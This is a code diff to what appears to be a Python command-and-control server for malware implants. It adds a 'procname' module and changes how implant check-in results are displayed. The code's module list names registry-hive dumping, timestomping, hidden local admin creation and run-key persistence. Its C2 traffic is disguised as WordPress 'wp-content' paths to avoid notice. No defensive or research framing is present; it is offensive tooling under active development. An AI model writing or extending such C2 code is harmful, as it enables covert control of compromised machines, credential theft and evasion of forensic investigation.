@@ -213,6 +213,7 @@ MODULE_DESC = {
     'tokeninfo':'check if token is elevated',
     'pipes':     'exec commands and capture output',
     'logged-in': 'WTS session users',
+    'procname': 'implant process name',
     'dumphives': 'dump registry hives',
     'stomp':     'timestomp preset paths',
     'newadmin':   'hidden local admin',
@@ -787,12 +788,6 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
             try:
                 session.checkin()
 
-                if session.pending_task and session.pending_task_announced:
-                    _, label = session.pending_task
-                    session.pending_task = None
-                    session.pending_task_announced = False
-                    session.loaded_modules.add(label)
-
                 if session.task_queue:
                     task_file = session.task_queue.pop(0)
                     if os.path.exists(task_file):
@@ -946,6 +941,9 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
                             decoded = pend + (decoded or '')
                         session.cmd_output_pending = ''
             display = decoded if decoded else 'N/A'
+            pending_label = ''
+            if session and session.pending_task:
+                pending_label = (session.pending_task[1] or '').lower()
             if self.path.startswith('/share/wp-content/themes'):
                 val = display.strip()
                 if val == '1':
@@ -958,9 +956,10 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
                     display = '[red3]Failed to get token information[/red3]'
             elif self.path.startswith('/share/wp-content/plugins'):
                 val = display.strip()
-                if 'logged-on' in self.path:
+                if 'logged-on' in self.path or pending_label in ('logged-in', 'logged-on'):
                     display = f'[grey58]Logged On: [/grey58]\n[plum2]{val}[/plum2]'
-               
+                elif 'proc-name' in self.path or pending_label in ('procname', 'proc-name'):
+                    display = f'[grey58]Process: [/grey58][plum2]{val}[/plum2]'
                 else:
                     display = f'[grey58]Implant PID: [/grey58][plum2]{val}[/plum2]'
             elif self.path == '/share/wp-content/blog' or self.path.startswith('/share/wp-content/blog/'):
@@ -1297,7 +1296,7 @@ def command_input_thread():
                     DATA_MODULES = ['pid', 'hostname', 'tokeninfo', 'whoami']
                     ADMIN_MODULES = ['dumphives', 'newadmin', 'runkey']
                     KILL_MODULES = ['kill', 'killall', 'shutdown']
-                    UTIL_MODULES = ['pipes', 'stomp', 'logged-in']
+                    UTIL_MODULES = ['pipes', 'stomp', 'logged-in', 'procname']
                     priority = [n for n in (DATA_MODULES + ADMIN_MODULES + KILL_MODULES + UTIL_MODULES) if n in MODULES]
                     for name in priority + sorted(set(MODULES.keys()) - set(priority)):
                         path = MODULES[name]
